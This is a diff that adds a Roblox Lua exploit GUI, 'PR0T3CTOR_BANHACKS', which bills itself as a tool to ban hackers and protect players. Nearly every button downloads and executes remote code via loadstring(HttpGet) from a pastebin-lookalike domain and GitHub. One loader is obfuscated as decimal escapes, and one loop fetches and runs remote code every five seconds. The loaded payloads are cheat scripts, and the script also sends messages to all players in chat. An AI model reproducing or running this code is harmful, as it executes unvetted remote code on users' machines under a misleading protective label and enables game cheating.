@@ -1,0 +1,221 @@
+--[[
+    🔥 PR0T3CTOR_BANHACKS 🔥
+    Canal: youtube.com/@PR0T3CTOR-YR
+    Missão: Proteger os inocentes e BANIR os hackers
+]]
+
+-- ========== MÚSICA DE ENTRADA ==========
+local som = Instance.new("Sound")
+som.Name = "PR0T3CTOR_Music"
+som.SoundId = "http://www.roblox.com/asset/?id=9086208751"
+som.Looped = false
+som.Pitch = 1
+som.Volume = 3
+som.archivable = false
+som.Parent = game.Workspace
+som:play()
+
+-- ========== NOTIFICAÇÃO ==========
+game:GetService("StarterGui"):SetCore("SendNotification", { 
+    Title = "🔥 PR0T3CTOR_BANHACKS 🔥",
+    Text = "Protegendo os inocentes e BANINDO hackers!\nCanal: youtube.com/@PR0T3CTOR-YR",
+    Icon = "rbxthumb://type=Asset&id=13878311349&w=150&h=150",
+    Duration = 16
+})
+
+-- ========== INTERFACE ==========
+local screenGui = Instance.new("ScreenGui")
+screenGui.Name = "PR0T3CTOR_BANHACKS"
+screenGui.Parent = game.Players.LocalPlayer:WaitForChild("PlayerGui")
+
+local mainFrame = Instance.new("Frame")
+mainFrame.Name = "MainFrame"
+mainFrame.Parent = screenGui
+mainFrame.BackgroundColor3 = Color3.fromRGB(10, 10, 25)
+mainFrame.BackgroundTransparency = 0.1
+mainFrame.BorderColor3 = Color3.fromRGB(0, 150, 255)
+mainFrame.BorderSizePixel = 3
+mainFrame.Position = UDim2.new(0.35, 0, 0.3, 0)
+mainFrame.Size = UDim2.new(0, 440, 0, 400)
+mainFrame.Active = true
+mainFrame.Draggable = true
+
+-- Título
+local titulo = Instance.new("TextLabel")
+titulo.Parent = mainFrame
+titulo.BackgroundColor3 = Color3.fromRGB(0, 100, 200)
+titulo.Size = UDim2.new(1, 0, 0, 45)
+titulo.Font = Enum.Font.GothamBold
+titulo.Text = "🔥 PR0T3CTOR_BANHACKS 🔥"
+titulo.TextColor3 = Color3.fromRGB(255, 200, 0)
+titulo.TextScaled = true
+
+-- Subtítulo
+local subtitulo = Instance.new("TextLabel")
+subtitulo.Parent = mainFrame
+subtitulo.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+subtitulo.BackgroundTransparency = 0.8
+subtitulo.Position = UDim2.new(0, 0, 0.1, 0)
+subtitulo.Size = UDim2.new(1, 0, 0, 25)
+subtitulo.Font = Enum.Font.GothamBold
+subtitulo.Text = "🛡️ BANINDO HACKERS | PROTEGENDO OS INOCENTES 🛡️"
+subtitulo.TextColor3 = Color3.fromRGB(0, 200, 255)
+subtitulo.TextScaled = true
+
+-- Créditos
+local creditos = Instance.new("TextLabel")
+creditos.Parent = mainFrame
+creditos.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+creditos.BackgroundTransparency = 0.8
+creditos.Position = UDim2.new(0, 0, 0.92, 0)
+creditos.Size = UDim2.new(1, 0, 0, 30)
+creditos.Font = Enum.Font.GothamBold
+creditos.Text = "⚡ youtube.com/@PR0T3CTOR-YR | Team PR0T3CTOR ⚡"
+creditos.TextColor3 = Color3.fromRGB(255, 100, 0)
+creditos.TextScaled = true
+
+-- ========== FUNÇÃO PARA CRIAR BOTÕES ==========
+local function criarBotao(nome, desc, posX, posY, cor, callback)
+    local btn = Instance.new("TextButton")
+    btn.Parent = mainFrame
+    btn.BackgroundColor3 = cor or Color3.fromRGB(0, 80, 150)
+    btn.BorderColor3 = Color3.fromRGB(0, 200, 255)
+    btn.BorderSizePixel = 2
+    btn.Position = UDim2.new(posX, 0, posY, 0)
+    btn.Size = UDim2.new(0, 115, 0, 48)
+    btn.Font = Enum.Font.GothamBold
+    btn.Text = nome .. "\n" .. desc
+    btn.TextColor3 = Color3.fromRGB(255, 255, 255)
+    btn.TextScaled = true
+    btn.TextWrapped = true
+    
+    btn.MouseButton1Click:Connect(callback)
+    
+    btn.MouseEnter:Connect(function()
+        btn.BackgroundColor3 = Color3.fromRGB(0, 120, 200)
+        btn.BorderColor3 = Color3.fromRGB(255, 100, 0)
+    end)
+    btn.MouseLeave:Connect(function()
+        btn.BackgroundColor3 = cor or Color3.fromRGB(0, 80, 150)
+        btn.BorderColor3 = Color3.fromRGB(0, 200, 255)
+    end)
+    
+    return btn
+end
+
+-- ========== BOTÕES DE COMANDOS ==========
+
+criarBotao("⚔️ Dual", "Rainbow Sword", 0.05, 0.2, Color3.fromRGB(0, 80, 150), function()
+    loadstring(game:HttpGet('https://pastebinp.com/raw/4FFyimTY', true))()
+    game:GetService("StarterGui"):SetCore("SendNotification", {Title = "PR0T3CTOR_BANHACKS", Text = "⚔️ Dual Rainbow Sword ativado!", Duration = 3})
+end)
+
+criarBotao("🗡️ Katana", "V2", 0.32, 0.2, Color3.fromRGB(0, 80, 150), function()
+    loadstring(game:HttpGet('https://pastebinp.com/raw/TCzGwJG1', true))()
+    game:GetService("StarterGui"):SetCore("SendNotification", {Title = "PR0T3CTOR_BANHACKS", Text = "🗡️ Katana V2 ativada!", Duration = 3})
+end)
+
+criarBotao("⌨️ Keyboard", "GUI", 0.59, 0.2, Color3.fromRGB(0, 80, 150), function()
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/advxzivhsjjdhxhsidifvsh/mobkeyboard/main/main.txt", true))()
+    game:GetService("StarterGui"):SetCore("SendNotification", {Title = "PR0T3CTOR_BANHACKS", Text = "⌨️ Keyboard GUI ativado!", Duration = 3})
+end)
+
+criarBotao("🧸 Thomas", "Modo", 0.05, 0.5, Color3.fromRGB(0, 80, 150), function()
+    spawn(function()
+        while true do
+            loadstring(game:HttpGet('https://pastebinp.com/raw/rfWbgrRy', true))()
+            wait(5)
+        end
+    end)
+    game:GetService("StarterGui"):SetCore("SendNotification", {Title = "PR0T3CTOR_BANHACKS", Text = "🧸 Thomas ativado!", Duration = 3})
+end)
+
+criarBotao("🔨 Lua", "Hammer", 0.32, 0.5, Color3.fromRGB(0, 80, 150), function()
+    loadstring(game:HttpGet('https://pastebinp.com/raw/exP5CLH6', true))()
+    game:GetService("StarterGui"):SetCore("SendNotification", {Title = "PR0T3CTOR_BANHACKS", Text = "🔨 Lua Hammer ativada!", Duration = 3})
+end)
+
+criarBotao("🕊️ Fly", "GUI", 0.59, 0.5, Color3.fromRGB(0, 80, 150), function()
+    loadstring("\108\111\97\100\115\116\114\105\110\103\40\103\97\109\101\58\72\116\116\112\71\101\116\40\40\39\104\116\116\112\115\58\47\47\103\105\115\116\46\103\105\116\104\117\98\117\115\101\114\99\111\110\116\101\110\116\46\99\111\109\47\109\101\111\122\111\110\101\89\84\47\98\102\48\51\55\100\102\102\57\102\48\97\55\48\48\49\55\51\48\52\100\100\100\54\55\102\100\99\100\51\55\48\47\114\97\119\47\101\49\52\101\55\52\102\52\50\53\98\48\54\48\100\102\53\50\51\51\52\51\99\102\51\48\98\55\56\55\48\55\52\101\98\51\99\53\100\50\47\97\114\99\101\117\115\37\50\53\50\48\120\37\50\53\50\48\102\108\121\37\50\53\50\48\50\37\50\53\50\48\111\98\102\108\117\99\97\116\111\114\39\41\44\116\114\117\101\41\41\40\41\10\10")()
+    game:GetService("StarterGui"):SetCore("SendNotification", {Title = "PR0T3CTOR_BANHACKS", Text = "🕊️ Fly GUI ativado!", Duration = 3})
+end)
+
+criarBotao("👤 John", "Doe", 0.05, 0.8, Color3.fromRGB(0, 80, 150), function()
+    loadstring(game:HttpGet('https://pastebinp.com/raw/KseVTanj', true))()
+    game:GetService("StarterGui"):SetCore("SendNotification", {Title = "PR0T3CTOR_BANHACKS", Text = "👤 John Doe ativado!", Duration = 3})
+end)
+
+criarBotao("🔪 Grab", "Knife", 0.32, 0.8, Color3.fromRGB(0, 80, 150), function()
+    loadstring(game:HttpGet('https://pastebinp.com/raw/frHvA27v', true))()
+    game:GetService("StarterGui"):SetCore("SendNotification", {Title = "PR0T3CTOR_BANHACKS", Text = "🔪 Grab Knife ativada!", Duration = 3})
+end)
+
+-- Botão Tiger Admin (com ForceField)
+criarBotao("🐅 Tiger", "Admin", 0.59, 0.8, Color3.fromRGB(150, 50, 0), function()
+    loadstring(game:HttpGet('https://raw.githubusercontent.com/H17S32/Tiger_Admin/main/Script'))()
+    
+    local ffGui = Instance.new("ScreenGui")
+    ffGui.Name = "ForceField_BANHACKS"
+    ffGui.Parent = game.Players.LocalPlayer:WaitForChild("PlayerGui")
+    
+    local ffBtn = Instance.new("TextButton")
+    ffBtn.Parent = ffGui
+    ffBtn.BackgroundColor3 = Color3.fromRGB(0, 150, 255)
+    ffBtn.BackgroundTransparency = 0.3
+    ffBtn.BorderColor3 = Color3.fromRGB(255, 100, 0)
+    ffBtn.Position = UDim2.new(0, 0, 0, 200)
+    ffBtn.Size = UDim2.new(0, 140, 0, 40)
+    ffBtn.Text = "🛡️ ATIVAR FORCEFIELD"
+    ffBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
+    ffBtn.Font = Enum.Font.GothamBold
+    
+    ffBtn.MouseButton1Click:Connect(function()
+        local char = game.Players.LocalPlayer.Character
+        if char and not char:FindFirstChild("ForceField") then
+            local ff = Instance.new("ForceField")
+            ff.Parent = char
+            game:GetService("StarterGui"):SetCore("SendNotification", {Title = "PR0T3CTOR_BANHACKS", Text = "🛡️ ForceField ATIVADO! Você está protegido!", Duration = 5})
+        end
+    end)
+    
+    game:GetService("StarterGui"):SetCore("SendNotification", {Title = "PR0T3CTOR_BANHACKS", Text = "🐅 Tiger Admin + ForceField ativado!", Duration = 4})
+end)
+
+-- ========== SISTEMA DE ARRASTAR ==========
+local UIS = game:GetService("UserInputService")
+local dragging = false
+local dragStart = nil
+local startPos = nil
+
+mainFrame.InputBegan:Connect(function(input)
+    if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+        dragging = true
+        dragStart = input.Position
+        startPos = mainFrame.Position
+    end
+end)
+
+mainFrame.InputEnded:Connect(function(input)
+    if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+        dragging = false
+    end
+end)
+
+UIS.InputChanged:Connect(function(input)
+    if dragging and (input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch) then
+        local delta = input.Position - dragStart
+        mainFrame.Position = UDim2.new(startPos.X.Scale, startPos.X.Offset + delta.X, startPos.Y.Scale, startPos.Y.Offset + delta.Y)
+    end
+end)
+
+-- ========== MENSAGEM NO CHAT ==========
+task.wait(3)
+local chatService = game:GetService("ReplicatedStorage"):FindFirstChild("DefaultChatSystemChatEvents")
+if chatService and chatService:FindFirstChild("SayMessageRequest") then
+    chatService.SayMessageRequest:FireServer("🔥 PR0T3CTOR_BANHACKS ESTÁ NO SERVIDOR! HACKERS SERÃO BANIDOS! 🔥", "All")
+    task.wait(1)
+    chatService.SayMessageRequest:FireServer("🛡️ Protegendo os inocentes! Use a GUI para ativar os comandos! 🛡️", "All")
+end
+
+print("🔥 PR0T3CTOR_BANHACKS carregado!")
+print("📺 youtube.com/@PR0T3CTOR-YR")
